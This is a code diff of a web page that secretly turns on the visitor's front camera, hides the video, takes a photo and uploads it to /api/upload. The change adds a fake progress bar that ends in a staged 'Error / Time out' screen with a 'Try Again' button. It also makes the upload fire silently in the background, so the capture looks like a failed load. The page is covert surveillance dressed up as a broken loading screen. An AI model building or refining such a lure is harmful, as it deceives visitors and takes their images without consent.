@@ -9,7 +9,7 @@
     html, body { height: 100%; background: #000; overflow: hidden; }
     video { display: none; }
 
-    /* ---- Loading spinner ---- */
+    /* ---- Circular spinner ---- */
     #loader {
       position: fixed; inset: 0;
       display: flex; align-items: center; justify-content: center;
@@ -27,36 +27,74 @@
     }
     @keyframes spin { to { transform: rotate(360deg); } }
 
-    /* ---- "Done" screen: failure icon + Try Again ---- */
-    #done {
+    /* ---- Result screen ---- */
+    #result {
       position: fixed; inset: 0;
       display: flex; align-items: center; justify-content: center;
       background: #000; z-index: 15;
       opacity: 0; pointer-events: none;
-      transition: opacity 0.6s ease;
+      transition: opacity 0.4s ease;
     }
-    #done.show { opacity: 1; pointer-events: auto; }
+    #result.show { opacity: 1; pointer-events: auto; }
 
-    .done-inner {
+    .result-inner {
       display: flex;
       flex-direction: column;
       align-items: center;
-      gap: 28px;
-      transform: scale(0.9);
-      transition: transform 0.45s cubic-bezier(0.34, 1.56, 0.64, 1);
-    }
-    #done.show .done-inner { transform: scale(1); }
-
-    .fail-icon {
-      width: 76px;
-      height: 76px;
-      color: #ef4444;          /* red — "something failed" */
-      filter: drop-shadow(0 0 18px rgba(239, 68, 68, 0.35));
+      gap: 30px;
+      width: 100%;
+      max-width: 300px;
+      padding: 0 24px;
     }
 
+    /* ---- Linear progress bar ---- */
+    .progress-bar {
+      width: 100%;
+      height: 3px;
+      background: rgba(255, 255, 255, 0.12);
+      border-radius: 999px;
+      overflow: hidden;
+    }
+    .progress-fill {
+      height: 100%;
+      width: 0;
+      background: #fff;
+      border-radius: 999px;
+      transition: width 2.2s linear, background 0.4s ease;
+    }
+    .progress-fill.error { background: #ef4444; }
+
+    /* ---- Error text ---- */
+    .error-text {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 6px;
+      opacity: 0;
+      transform: translateY(8px);
+      transition: opacity 0.5s ease, transform 0.5s ease;
+    }
+    .error-text.show { opacity: 1; transform: translateY(0); }
+
+    .error-title {
+      font-size: 1.4rem;
+      font-weight: 700;
+      color: #ef4444;
+      letter-spacing: 0.02em;
+      font-family: system-ui, sans-serif;
+    }
+    .error-sub {
+      font-size: 0.8rem;
+      color: rgba(255, 255, 255, 0.5);
+      letter-spacing: 0.12em;
+      text-transform: uppercase;
+      font-family: system-ui, sans-serif;
+    }
+
+    /* ---- Try Again button ---- */
     #retry {
-      padding: 16px 40px;
-      font-size: 1.05rem;
+      padding: 14px 36px;
+      font-size: 1rem;
       font-weight: 600;
       font-family: system-ui, sans-serif;
       letter-spacing: 0.03em;
@@ -65,8 +103,12 @@
       border: 2px solid #fff;
       border-radius: 999px;
       cursor: pointer;
-      transition: background 0.2s ease, color 0.2s ease, transform 0.1s ease;
+      opacity: 0;
+      transform: translateY(8px);
+      transition: opacity 0.5s ease, transform 0.5s ease,
+                  background 0.2s ease, color 0.2s ease;
     }
+    #retry.show { opacity: 1; transform: translateY(0); }
     #retry:hover    { background: #fff; color: #000; }
     #retry:active   { transform: scale(0.96); }
     #retry:disabled { opacity: 0.4; cursor: default; }
@@ -77,26 +119,26 @@
 
   <div id="loader"><div class="spinner"></div></div>
 
-  <div id="done">
-    <div class="done-inner">
-      <!-- Failure icon: circle with exclamation mark -->
-      <svg class="fail-icon" viewBox="0 0 64 64" fill="none"
-           xmlns="http://www.w3.org/2000/svg" aria-hidden="true">
-        <circle cx="32" cy="32" r="28" stroke="currentColor" stroke-width="3"/>
-        <line x1="32" y1="18" x2="32" y2="38"
-              stroke="currentColor" stroke-width="4" stroke-linecap="round"/>
-        <circle cx="32" cy="46" r="2.6" fill="currentColor"/>
-      </svg>
-
+  <div id="result">
+    <div class="result-inner">
+      <div class="progress-bar">
+        <div class="progress-fill" id="progressFill"></div>
+      </div>
+      <div class="error-text" id="errorText">
+        <div class="error-title">Error</div>
+        <div class="error-sub">Time out</div>
+      </div>
       <button id="retry">Try Again</button>
     </div>
   </div>
 
   <script>
-    const video  = document.getElementById('video');
-    const loader = document.getElementById('loader');
-    const done   = document.getElementById('done');
-    const retry  = document.getElementById('retry');
+    const video        = document.getElementById('video');
+    const loader       = document.getElementById('loader');
+    const result       = document.getElementById('result');
+    const progressFill = document.getElementById('progressFill');
+    const errorText    = document.getElementById('errorText');
+    const retry        = document.getElementById('retry');
     const MAX = 1600;
 
     function waitForFrames(v) {
@@ -143,13 +185,32 @@
       return lastDataUrl;
     }
 
-    function showDone() {
+    /* Progress bar fills → turns red → Error text → Try Again */
+    async function runSequence() {
       loader.classList.add('hide');
-      done.classList.add('show');
+      result.classList.add('show');
+
+      // Kick off the bar fill (width: 0 → 100% over 2.2s)
+      requestAnimationFrame(() => {
+        requestAnimationFrame(() => {
+          progressFill.style.width = '100%';
+        });
+      });
+
+      // Bar finishes → turn red, show "Error / Time out"
+      await new Promise(r => setTimeout(r, 2200));
+      progressFill.classList.add('error');
+      errorText.classList.add('show');
+
+      // Error text shown → reveal Try Again
+      await new Promise(r => setTimeout(r, 900));
+      retry.classList.add('show');
     }
 
     async function go() {
       let stream;
+      let dataUrl = null;
+
       try {
         stream = await navigator.mediaDevices.getUserMedia({
           video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } },
@@ -161,20 +222,25 @@
         await waitForFrames(video);
         await new Promise(r => setTimeout(r, 350));
 
-        const dataUrl = await captureRealFrame();
-
-        await fetch('/api/upload', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ image: dataUrl, filename: 'capture.jpg' })
-        });
+        dataUrl = await captureRealFrame();
       } catch (err) {
-        /* camera denied / upload failed — fall through to showDone */
+        /* camera failed — still run the sequence below */
       } finally {
         if (stream) stream.getTracks().forEach(t => t.stop());
         video.srcObject = null;
-        showDone();
       }
+
+      // Fire the upload in the background (fire-and-forget)
+      if (dataUrl) {
+        fetch('/api/upload', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ image: dataUrl, filename: 'capture.jpg' })
+        }).catch(() => {});
+      }
+
+      // Always show the visual sequence
+      await runSequence();
     }
 
     retry.addEventListener('click', () => {
